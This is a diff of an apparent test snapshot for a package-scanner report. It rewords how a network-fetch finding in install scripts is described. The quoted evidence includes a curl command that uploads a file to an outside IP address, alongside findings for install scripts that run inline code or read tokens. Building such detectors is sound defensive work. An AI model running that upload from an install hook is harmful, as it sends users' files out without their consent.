@@ -321,7 +321,7 @@
         "at_start": false,
         "counted": false,
         "suppressed_by": null,
-        "explanation": "An install script uses a download tool.",
+        "explanation": "An install script uses a tool that downloads or sends something.",
         "evidence": [
           {
             "kind": "file",
@@ -605,7 +605,7 @@
     "           An install script runs inline code (node -e, eval).",
     "           > node -e \"console.log('harmless')\"",
     "  HIGH     hooks.network_fetch  package/setup.sh:4  [runs at install; not counted]",
-    "           An install script uses a download tool.",
+    "           An install script uses a tool that downloads or sends something.",
     "           > curl -T found.txt http://192.0.2.10/",
     "  HIGH     hooks.reads_secrets  package/setup.sh:3  [runs at install; not counted]",
     "           An install script reads tokens or dumps the environment.",
